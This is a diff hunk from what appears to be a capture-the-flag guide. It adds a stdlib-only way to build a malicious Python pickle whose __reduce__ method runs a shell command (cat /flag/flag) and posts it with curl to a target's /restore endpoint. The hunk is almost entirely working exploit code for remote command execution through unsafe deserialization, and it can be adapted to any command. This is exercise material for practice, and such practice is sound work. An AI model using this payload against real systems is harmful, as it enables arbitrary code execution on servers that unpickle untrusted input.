@@ -18,6 +18,12 @@ Base64-decode it (`echo '<blob>' | base64 -d | xxd | head`).
 ```bash
 curl -s --data-urlencode "blob=$(python scripts/injection/pickle_payload.py --read /flag/flag)" $T/restore
 curl -s --data-urlencode "blob=$(python scripts/injection/pickle_payload.py --cmd 'cat /flag/flag')" $T/restore
+# without the script: plain python3 (stdlib only) builds the same blob
+B=$(python3 -c 'import pickle,base64,subprocess
+class P:
+    def __reduce__(s): return (subprocess.check_output, (["/bin/sh","-c","cat /flag/flag"],))
+print(base64.b64encode(pickle.dumps(P())).decode())')
+curl -s --data-urlencode "blob=$B" $T/restore
 ```
 (Git Bash: prefix `MSYS_NO_PATHCONV=1`.)
 | You see | Go |
